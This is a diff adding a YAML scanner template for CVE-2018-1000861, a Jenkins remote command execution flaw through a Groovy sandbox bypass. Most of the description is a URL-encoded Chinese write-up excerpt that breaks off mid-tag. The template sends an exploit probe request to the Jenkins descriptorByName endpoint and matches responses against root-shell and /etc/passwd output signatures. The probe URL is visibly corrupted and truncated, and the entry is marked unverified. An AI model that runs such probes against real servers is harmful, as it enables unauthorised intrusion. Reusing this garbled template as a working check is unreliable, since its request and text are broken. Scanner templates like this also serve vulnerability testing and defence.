@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-3286'
+Name: '（CVE-2018-1000861）Jenkins 远程命令执行漏洞'
+CVEId: 'CVE-2018-1000861'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/securityRealm/user/admin/descriptorByName/org.jenkinsci.pl?ugins.scriptsecurity.sandbox.groovy.SecureGroovyScript/checkScriptsandbox=true&value=public%20class%20x%20{public%20x'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2018-1000861）Jenkins 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="de6bcdc4" data-lake-id="632d0fd0c65b14da3f1b3a4766dda73a"%3E（CVE-2018-1000861）Jenkins 远程命令执行漏洞%3C/h1%3E%3Cp data-lake-id="c448f688872ca3235306b819db582003"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="bfefbd4d09436795f376f342d5dedc23"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="2c583bec219f81d4a524b1fafac16cad"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="98d82e1a8fc06f589463de777ef0b0d3"%3EJenkins使用Stapler框架开发，其允许用户通过URL%3C/p%3E%3Cp data-lake-id="12d5419cf1f8c41348314cf2d5c28fc6"%3EPATH来调用一次public方法。由于这个过程没有做限制，攻击者可以构造一些特殊的PATH来执行一些敏感的Java方法。%3C/p%3E%3Cp data-lake-id="7ba560c29246e19d1b2b41b71ed145eb"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="826dee225c003fd1144770394a0ee73c"%3E通过这个漏洞，我们可以找到很多可供利用的利用链。其中最严重的就是绕过Groovy沙盒导致未授权用户可执行任意命令：Jenkins在沙盒中执行Groovy前会先检查脚本是否有错误，检查操作是没有沙盒的，攻击者可以通过Meta-Programming的方式，在检查这个步骤时执行任意命令。%3C/p%3E%3Cp data-lake-id="64dd4834e6f2a1aeadec80ff9163a7ff"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="53be941c832b0aad87104ea572cb83fd"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="5e12b76a4cbeb0a54ee137292e534
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-391）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100391
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2018-1000861）Jenkins 远程命令执行漏洞
+    Description: |
+      【语料描述】（CVE-2018-1000861）Jenkins 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="de6bcdc4" data-lake-id="632d0fd0c65b14da3f1b3a4766dda73a"%3E（CVE-2018-1000861）Jenkins 远程命令执行漏洞%3C/h1%3E%3Cp data-lake-id="c448f688872ca3235306b819db582003"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="bfefbd4d09436795f376f342d5dedc23"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="2c583bec219f81d4a524b1fafac16cad"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="98d82e1a8fc06f589463de777ef0b0d3"%3EJenkins使用Stapler框架开发，其允许用户通过URL%3C/p%3E%3Cp data-lake-id="12d5419cf1f8c41348314cf2d5c28fc6"%3EPATH来调用一次public方法。由于这个过程没有做限制，攻击者可以构造一些特殊的PATH来执行一些敏感的Java方法。%3C/p%3E%3Cp data-lake-id="7ba560c29246e19d1b2b41b71ed145eb"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="826dee225c003fd1144770394a0ee73c"%3E通过这个漏洞，我们可以找到很多可供利用的利用链。其中最严重的就是绕过Groovy沙盒导致未授权用户可执行任意命令：Jenkins在沙盒中执行Groovy前会先检查脚本是否有错误，检查操作是没有沙盒的，攻击者可以通过Meta-Programming的方式，在检查这个步骤时执行任意命令。%3C/p%3E%3Cp data-lake-id="64dd4834e6f2a1aeadec80ff9163a7ff"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="53be941c832b0aad87104ea572cb83fd"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="5e12b76a4cbeb0a54ee137292e534
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-391）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-391)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-391). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
